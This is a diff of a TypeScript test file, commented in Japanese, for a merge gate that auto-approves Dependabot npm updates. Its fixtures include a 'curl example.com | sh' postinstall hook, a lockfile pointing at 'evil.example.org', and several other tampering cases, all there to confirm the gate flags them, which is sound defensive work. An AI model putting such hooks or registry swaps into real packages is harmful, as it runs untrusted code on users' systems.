@@ -8,6 +8,7 @@ import {
   commentBody,
   decide,
   dependabotBump,
+  lockChanges,
   packageJsonConcerns,
   parseApprove,
   parseVerdict,
@@ -355,93 +356,153 @@ test("decide: dependabot のメジャー更新は、その理由を先頭にし�
   assert.match(result.description, /^レビューをお願いします: dependabot の PR だが/);
 });
 
-// dependabot の npm の更新（PR 192 の差分の形）。
+// dependabot の npm の更新（PR 192 の package.json の差分の形と、package-lock.json の中身）。
 const npmPackagePatch = (name: string, from: string, to: string) =>
   `@@ -28,7 +28,7 @@\n     "knip": "6.54.0",\n-    "${name}": "${from}",\n+    "${name}": "${to}",\n     "typescript": "6.0.3",`;
-const npmLockPatch = (name: string, from: string, to: string, extra = "") => {
-  const base = name.split("/").pop();
-  return [
-    "@@ -15,7 +15,7 @@",
-    '         "knip": "6.54.0",',
-    `-        "${name}": "${from}",`,
-    `+        "${name}": "${to}",`,
-    '         "typescript": "6.0.3",',
-    "@@ -2659,9 +2659,9 @@",
-    "     },",
-    `     "node_modules/${name}": {`,
-    `-      "version": "${from}",`,
-    `-      "resolved": "https://registry.npmjs.org/${name}/-/${base}-${from}.tgz",`,
-    `-      "integrity": "sha512-${"a".repeat(86)}==",`,
-    `+      "version": "${to}",`,
-    `+      "resolved": "https://registry.npmjs.org/${name}/-/${base}-${to}.tgz",`,
-    `+      "integrity": "sha512-${"b".repeat(86)}==",`,
-    extra,
-    '       "dev": true,',
-  ]
-    .filter(Boolean)
-    .join("\n");
-};
+const tarball = (name: string, version: string) => `https://registry.npmjs.org/${name}/-/${name.split("/").pop()}-${version}.tgz`;
+const entry = (name: string, version: string, extra: Record<string, unknown> = {}) => ({
+  version,
+  resolved: tarball(name, version),
+  integrity: `sha512-${version.replace(/\./g, "A")}${"a".repeat(80)}==`,
+  dev: true,
+  ...extra,
+});
+// packages: "node_modules/<名前>" を除いたキーごとの [版, 追加の項目]
+const lock = (dev: Record<string, string>, packages: Record<string, [string, Record<string, unknown>?]>) => ({
+  name: "chrome-command-palette",
+  lockfileVersion: 3,
+  requires: true,
+  packages: {
+    "": { name: "chrome-command-palette", license: "MIT", devDependencies: dev },
+    ...Object.fromEntries(Object.entries(packages).map(([name, [version, extra]]) => [`node_modules/${name}`, entry(name, version, extra)])),
+  },
+});
+const NOW = new Date("2026-12-25T00:00:00Z");
+const OLD = "2026-12-01T00:00:00Z";
 const npmFiles = (name: string, from: string, to: string, dir = "") => [
   file(`${dir}package.json`, { patch: npmPackagePatch(name, from, to) }),
-  file(`${dir}package-lock.json`, { patch: npmLockPatch(name, from, to) }),
+  file(`${dir}package-lock.json`, { patch: "（中身で比べるので読まない）" }),
 ];
-const head = (name: string, version: string, dir = ""): Map<string, PackageJson> => new Map([[dir, { devDependencies: { [name]: version } }]]);
-const npmBump = (files: PrFile[], headPackages: Map<string, PackageJson>) => dependabotBump({ author: "dependabot[bot]", files, headPackages });
+// name を from から to に上げる PR の判定。base と head の lockfile は、ほかの付け替えを足せる。
+const npmBump = (
+  name: string,
+  from: string,
+  to: string,
+  { dir = "", others = {}, removed = {}, times = {}, headDev }: { dir?: string; others?: Record<string, [string, Record<string, unknown>?]>; removed?: Record<string, [string]>; times?: Record<string, string>; headDev?: Record<string, string> } = {},
+) => {
+  const base = lock({ [name]: from }, { [name]: [from], ...removed });
+  const head = lock({ [name]: to }, { [name]: [to], ...others });
+  const publishedAt = new Map([[`${name}@${to}`, OLD], ...Object.entries(others).map(([n, [v]]): [string, string] => [`${n}@${v}`, OLD]), ...Object.entries(times)]);
+  return dependabotBump({
+    author: "dependabot[bot]",
+    files: npmFiles(name, from, to, dir),
+    headPackages: new Map([[dir, { devDependencies: headDev ?? { [name]: to } }]]),
+    locks: new Map([[dir, { base, head }]]),
+    publishedAt,
+    now: NOW,
+  })!;
+};
 
 test("dependabotBump: npm の devDependencies のマイナーとパッチの更新は通す", () => {
-  for (const [name, to] of [
-    ["playwright-core", "1.65.2"],
-    ["playwright-core", "1.66.0"],
-    ["@types/chrome", "0.3.11"],
+  for (const [name, from, to] of [
+    ["playwright-core", "1.65.1", "1.65.2"],
+    ["playwright-core", "1.65.1", "1.66.0"],
+    ["@types/chrome", "0.3.10", "0.3.11"],
   ]) {
-    const from = name === "@types/chrome" ? "0.3.10" : "1.65.1";
-    const result = npmBump(npmFiles(name, from, to), head(name, to))!;
+    const result = npmBump(name, from, to);
     assert.equal(result.ok, true, `${name} ${to}: ${result.reason}`);
     assert.match(result.reason, new RegExp(name.replace("/", "\\/")));
   }
-  const demo = npmBump(npmFiles("playwright-core", "1.65.1", "1.65.2", "scripts/demo/"), head("playwright-core", "1.65.2", "scripts/demo/"))!;
+  const demo = npmBump("playwright-core", "1.65.1", "1.65.2", { dir: "scripts/demo/" });
   assert.equal(demo.ok, true, demo.reason);
 });
 
+test("dependabotBump: 間接的な依存の付け替え、追加、削除も、公開から 7 日経っていれば通す", () => {
+  // PR 239 の形: eslint を上げると eslint-scope が上がり、esrecurse が消え、別のパッケージが足される
+  const result = npmBump("eslint", "10.16.0", "10.17.0", {
+    removed: { "eslint-scope": ["9.1.2"], esrecurse: ["4.3.0"] },
+    others: { "eslint-scope": ["9.1.3"], "@eslint/new-thing": ["1.0.0"] },
+  });
+  assert.equal(result.ok, true, result.reason);
+});
+
+test("dependabotBump: 公開から 7 日経っていないか、公開日時が分からない間接的な依存があると人間", () => {
+  const fresh = npmBump("eslint", "10.16.0", "10.17.0", { others: { "eslint-scope": ["9.1.3"] }, times: { "eslint-scope@9.1.3": "2026-12-20T00:00:00Z" } });
+  assert.equal(fresh.ok, false);
+  assert.match(fresh.reason, /eslint-scope@9\.1\.3 は公開から 7 日経っていない/);
+  const unknown = npmBump("eslint", "10.16.0", "10.17.0", { others: { "eslint-scope": ["9.1.3"] }, times: { "eslint-scope@9.1.3": "" } });
+  assert.equal(unknown.ok, false);
+  assert.match(unknown.reason, /公開日時が分からない/);
+  // 直接の依存も同じ
+  assert.equal(npmBump("eslint", "10.16.0", "10.17.0", { times: { "eslint@10.17.0": "2026-12-24T00:00:00Z" } }).ok, false);
+});
+
 test("dependabotBump: npm のメジャー更新と、0.x のマイナー更新は人間", () => {
-  const major = npmBump(npmFiles("@types/node", "24.19.4", "26.6.11"), head("@types/node", "26.6.11"))!;
+  const major = npmBump("@types/node", "24.19.4", "26.6.11");
   assert.equal(major.ok, false);
   assert.match(major.reason, /@types\/node のメジャーバージョンが変わる/);
-  const zero = npmBump(npmFiles("@informalsystems/quint", "0.34.0", "0.35.0"), head("@informalsystems/quint", "0.35.0"))!;
+  const zero = npmBump("@informalsystems/quint", "0.34.0", "0.35.0");
   assert.equal(zero.ok, false);
   assert.match(zero.reason, /メジャーバージョンが変わる/);
 });
 
-test("dependabotBump: npm の付け替え以外の変更があると人間", () => {
-  const name = "playwright-core";
-  const ng = (lock: string, pkg = npmPackagePatch(name, "1.65.1", "1.65.2"), headPackages: Map<string, PackageJson> = head(name, "1.65.2")) =>
-    npmBump([file("package.json", { patch: pkg }), file("package-lock.json", { patch: lock })], headPackages)!.ok;
-  // install スクリプトが増える
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2", '+      "hasInstallScript": true,')), false);
-  // 間接的な依存が増える
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2") + '\n     },\n     "node_modules/evil": {\n+      "version": "1.0.0",'), false);
+test("dependabotBump: lockfile の中身があやしいと人間", () => {
+  const ng = (others: Record<string, [string, Record<string, unknown>?]>) => npmBump("eslint", "10.16.0", "10.17.0", { others }).ok;
+  // install スクリプトがある
+  assert.equal(ng({ evil: ["1.0.0", { hasInstallScript: true }] }), false);
   // 別のレジストリから取る
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2").replace('+      "resolved": "https://registry.npmjs.org', '+      "resolved": "https://evil.example.org')), false);
+  assert.equal(ng({ evil: ["1.0.0", { resolved: "https://evil.example.org/evil-1.0.0.tgz" }] }), false);
   // 別のパッケージの tarball を指す
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2").replace(`/-/${name}-1.65.2.tgz`, "/-/evil-1.65.2.tgz")), false);
-  // package.json の scripts も変わる
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2"), npmPackagePatch(name, "1.65.1", "1.65.2") + '\n+    "postinstall": "curl example.com | sh",'), false);
-  // dependencies の更新（head の devDependencies にない）
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2"), undefined, new Map([["", { dependencies: { [name]: "1.65.2" } }]])), false);
-  // 範囲指定にする
-  assert.equal(ng(npmLockPatch(name, "1.65.1", "1.65.2"), npmPackagePatch(name, "1.65.1", "^1.65.2")), false);
+  assert.equal(ng({ evil: ["1.0.0", { resolved: tarball("other", "1.0.0") }] }), false);
+  // git やローカルのパッケージ
+  assert.equal(ng({ evil: ["1.0.0", { link: true }] }), false);
+  // 別名で入れる
+  assert.equal(ng({ evil: ["1.0.0", { name: "other" }] }), false);
+  // 版を変えずに中身を差し替える
+  const base = lock({ eslint: "10.16.0" }, { eslint: ["10.16.0"], dep: ["1.0.0"] });
+  const head = lock({ eslint: "10.17.0" }, { eslint: ["10.17.0"], dep: ["1.0.0", { integrity: `sha512-${"b".repeat(86)}==` }] });
+  assert.match(lockChanges(base, head).concerns[0], /版を変えずに中身（integrity）が変わる/);
+  // 版を変えずに peer や libc の付記だけが変わる（PR 238、241）のは問題ない
+  const noted = lock({ eslint: "10.17.0" }, { eslint: ["10.17.0"], dep: ["1.0.0", { peer: true, libc: ["glibc"] }] });
+  assert.deepEqual(lockChanges(base, noted).concerns, []);
+  assert.deepEqual(lockChanges(base, noted).changed, [{ name: "eslint", version: "10.17.0" }]);
+  // ルートの devDependencies 以外が変わる
+  const root = lock({ eslint: "10.17.0" }, { eslint: ["10.17.0"] });
+  (root.packages[""] as Record<string, unknown>).dependencies = { evil: "1.0.0" };
+  assert.match(lockChanges(base, root).concerns[0], /ルートの devDependencies 以外が変わる/);
+  // 読めない
+  assert.match(lockChanges(null, head).concerns[0], /読めない/);
+});
+
+test("dependabotBump: package.json の付け替え以外の変更や、devDependencies 以外の更新は人間", () => {
+  const name = "playwright-core";
+  const withPatch = (patch: string, headDev?: Record<string, string>) =>
+    dependabotBump({
+      author: "dependabot[bot]",
+      files: [file("package.json", { patch }), file("package-lock.json", { patch: "" })],
+      headPackages: new Map([["", headDev ? { dependencies: headDev } : { devDependencies: { [name]: "1.65.2" } }]]),
+      locks: new Map([["", { base: lock({ [name]: "1.65.1" }, { [name]: ["1.65.1"] }), head: lock({ [name]: "1.65.2" }, { [name]: ["1.65.2"] }) }]]),
+      publishedAt: new Map([[`${name}@1.65.2`, OLD]]),
+      now: NOW,
+    })!.ok;
+  assert.equal(withPatch(npmPackagePatch(name, "1.65.1", "1.65.2")), true);
+  assert.equal(withPatch(npmPackagePatch(name, "1.65.1", "1.65.2") + '\n+    "postinstall": "curl example.com | sh",'), false);
+  assert.equal(withPatch(npmPackagePatch(name, "1.65.1", "^1.65.2")), false);
+  assert.equal(withPatch(npmPackagePatch(name, "1.65.1", "1.65.2"), { [name]: "1.65.2" }), false);
+  // lockfile のルートが package.json と合わない
+  assert.equal(npmBump(name, "1.65.1", "1.65.2", { headDev: { [name]: "1.65.3" } }).ok, false);
 });
 
 test("dependabotBump: npm の片方のファイルだけや、対象外のディレクトリは人間", () => {
-  const [pkg, lock] = npmFiles("playwright-core", "1.65.1", "1.65.2");
-  assert.equal(npmBump([pkg], head("playwright-core", "1.65.2"))!.ok, false);
-  assert.equal(npmBump([lock], head("playwright-core", "1.65.2"))!.ok, false);
+  const [pkg, lockFile] = npmFiles("playwright-core", "1.65.1", "1.65.2");
+  const bump = (files: PrFile[], dir = "") => dependabotBump({ author: "dependabot[bot]", files, headPackages: new Map([[dir, { devDependencies: { "playwright-core": "1.65.2" } }]]) })!.ok;
+  assert.equal(bump([pkg]), false);
+  assert.equal(bump([lockFile]), false);
   // merge-gate の judge で secret を持って動く Claude Code は、人間が見る
-  const claude = npmFiles("@anthropic-ai/claude-code", "2.1.0", "2.1.1", ".github/merge-gate/claude/");
-  assert.equal(npmBump(claude, head("@anthropic-ai/claude-code", "2.1.1", ".github/merge-gate/claude/"))!.ok, false);
+  assert.equal(bump(npmFiles("@anthropic-ai/claude-code", "2.1.0", "2.1.1", ".github/merge-gate/claude/"), ".github/merge-gate/claude/"), false);
 });
 
 test("decide: dependabot の npm のパッチ更新は success", () => {
   const files = npmFiles("playwright-core", "1.65.1", "1.65.2");
-  assert.equal(decide({ paths: classify(files), verdict: null, dependabot: npmBump(files, head("playwright-core", "1.65.2")) }).state, "success");
+  assert.equal(decide({ paths: classify(files), verdict: null, dependabot: npmBump("playwright-core", "1.65.1", "1.65.2") }).state, "success");
 });
